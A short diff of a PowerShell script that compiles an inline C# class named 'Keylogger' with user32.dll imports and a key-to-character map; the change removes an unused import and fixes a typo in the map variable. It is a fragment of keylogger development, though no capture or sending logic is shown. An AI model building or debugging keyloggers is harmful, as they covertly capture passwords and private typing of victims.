@@ -8,7 +8,6 @@ $logDir = "$PSScriptRoot\logs"
 Add-Type @"
 using System;
 using System.Runtime.InteropServices;
-using System.Windows.Forms;
 
 public class Keylogger {
     [DllImport("user32.dll")]
@@ -88,7 +87,7 @@ $keyMap = @{
 }
 
 # Character mapping for regular keys
-[charMap = @{}
+$charMap = @{}
 for ($i = 65; $i -le 90; $i++) {
     $charMap[$i] = [char]$i
 }
